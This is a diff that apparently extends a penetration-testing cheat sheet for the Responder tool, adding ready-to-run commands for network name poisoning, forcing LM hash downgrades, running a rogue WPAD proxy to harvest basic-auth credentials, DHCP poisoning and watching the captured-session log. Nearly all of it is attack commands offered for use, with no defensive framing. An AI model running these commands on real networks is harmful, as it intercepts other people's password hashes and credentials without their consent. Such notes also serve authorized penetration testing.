@@ -4,4 +4,21 @@
 sudo sed -i 's/SMB = On/SMB = Off/' /etc/responder/Responder.conf
 
 # default
-sudo responder -I tun0
+sudo responder -I tun0 -v
+
+# passive
+sudo responder -I <interface> -Av
+
+# force lm hash downgrade
+sudo responder -I <interface> -lm
+
+# rogue WPAD proxy server basic auth credentials
+sudo responder -I <interface> -wFv
+
+# dhcp poisoning
+sudo responder -I <interface> -dv
+
+# logs
+tail -f /usr/share/responder/logs/Responder-Session.log
+
+$ interface: ip link show | awk -F': ' '/^[0-9]+: / {print $2}'
